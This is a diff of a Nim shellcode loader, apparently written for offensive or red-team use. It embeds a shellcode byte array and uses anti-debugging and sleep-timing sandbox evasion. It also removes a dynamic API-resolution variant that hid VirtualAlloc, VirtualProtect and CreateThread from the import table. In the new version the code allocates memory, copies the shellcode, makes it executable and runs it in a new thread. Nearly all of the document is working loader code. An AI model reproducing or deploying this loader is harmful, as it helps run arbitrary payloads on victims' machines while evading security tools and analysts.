@@ -33,65 +33,6 @@ var shellcode: array[322, byte] = [
 0x65,0x42,0x6f,0x78,0x00,0x75,0x73,0x65,0x72,0x33,0x32,0x2e,
 0x64,0x6c,0x6c,0x00]
 
-
-proc iat_VirtualAlloc(kernel32:HMODULE,len:SIZE_T): LPVOID=
-  let address_VirtualAlloc = GetProcAddress(kernel32,"VirtualAlloc")
-  # pointeur de fonction
-  type VirtualAllocFunc = proc(
-    address: LPVOID,
-    size: SIZE_T,
-    allocType:DWORD,
-    protect: DWORD
-    ): LPVOID {.stdcall.}
-
-  let pointer_VirtualAlloc = cast[VirtualAllocFunc](address_VirtualAlloc)
-
-  let buffer = pointer_VirtualAlloc(nil,len, MEM_COMMIT,PAGE_READWRITE)
-
-  return buffer
-
-
-proc iat_VirtualProtect(kernel32: HMODULE,mem_allocated: LPVOID,size:SIZE_T,new_protect: DWORD,old_protect: PDWORD ):bool=
-  
-  let address_virtualProtect = GetProcAddress(kernel32,"VirtualProtect")
-
-  type VirtualProtectFunc = proc(
-    address:LPVOID,
-    size : SIZE_T,
-    allocType:DWORD,
-    old_protect:PDWORD): WINBOOL {.stdcall.}
-
-  let pointer_VirtualProtect = cast[VirtualProtectFunc](address_virtualProtect)
-
-  let ret_val= pointer_VirtualProtect(mem_allocated,size,PAGE_EXECUTE_READ, old_protect)
-  return ret_val
-
-proc iat_CreateThread(kernel32:HMODULE,threadId:LPDWORD,mem_allocated:LPTHREAD_START_ROUTINE) : HANDLE = 
-  let address_CreateThread = GetProcAddress(kernel32,"CreateThread")
-
-  type CreateThreadFunc = proc(
-    security_attribute: LPSECURITY_ATTRIBUTES,
-    size: SIZE_T,
-    start_address: LPTHREAD_START_ROUTINE,
-    parameter: LPVOID,
-    flags: DWORD,
-    lpThreadId: LPDWORD
-  ): HANDLE {.stdcall.}
-  let pointer_createThread = cast[CreateThreadFunc](address_CreateThread)
-
-  let handle = pointer_createThread(
-  nil,
-  0,
-  mem_allocated,
-  nil,
-  0,
-  threadId
-  )
-
-  return handle
-
-
-
 proc isProcessRunning(target: string): bool=
   var pe : PROCESSENTRY32
   pe.dwsize = sizeof(PROCESSENTRY32).DWORD
@@ -240,9 +181,7 @@ proc check_debbuging():bool=
   echo "est"
   return true
 
-proc NimMain() {.cdecl, importc.}
-
-proc Test(){.stdcall, exportc, dynlib.}=
+proc Main() =
   let time_to_wait = 2.0
   let start = epochTime()
   sleep(int(time_to_wait * 1000))
@@ -250,28 +189,41 @@ proc Test(){.stdcall, exportc, dynlib.}=
   if now - start < time_to_wait:
     quit(0)
   discard check_debbuging()
-
-  let kernel32 = LoadLibraryA("kernel32.dll")
-  let allocated = iat_VirtualAlloc(kernel32,shellcode.len)
-
+  let processId = GetCurrentProcessId()
+  echo "Current process ID: ", processId
+  
+  # Allouer mémoire
+  var allocated: LPVOID = VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_READWRITE)
+  # Copier le shellcode obfusqué
   copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)
+  
   var oldProtect: DWORD
-
-  let iat_protect = iat_VirtualProtect(kernel32,allocated,shellcode.len,PAGE_EXECUTE_READ, addr old_protect)
-
-  if iat_protect == 0 :
-    quit(0)
-
+  
+  discard VirtualProtect(allocated , cast[SIZE_T](shellcode.len), 
+                         PAGE_EXECUTE_READ, addr oldProtect)
+  
+  # Créer le thread
   var threadId: DWORD
-  let thread = iat_CreateThread(kernel32,addr threadId,cast[LPTHREAD_START_ROUTINE](allocated))
-
+  let thread = CreateThread(
+    nil,
+    0,
+    cast[LPTHREAD_START_ROUTINE](allocated),
+    nil,
+    0,
+    addr threadId
+  )
+  
   if thread == 0:
-    echo "thread creation failed"
-  discard WaitForSingleObject(thread,INFINITE)
+    echo "Thread creation failed"
+    discard VirtualFree(allocated, 0, MEM_RELEASE)
+    return
+  
+  echo "Thread created with ID: ", threadId
+  discard WaitForSingleObject(thread, INFINITE)
   discard CloseHandle(thread)
   
-proc DllMain(hinstDLL: HINSTANCE, fdwReason: DWORD, lpvReserved: LPVOID): BOOL {.stdcall, exportc, dynlib.} =
-  if fdwReason == DLL_PROCESS_ATTACH:
-    NimMain()
-  
-  return true
+  # Nettoyer
+  discard VirtualFree(allocated, 0, MEM_RELEASE)
+
+when isMainModule:
+  Main()
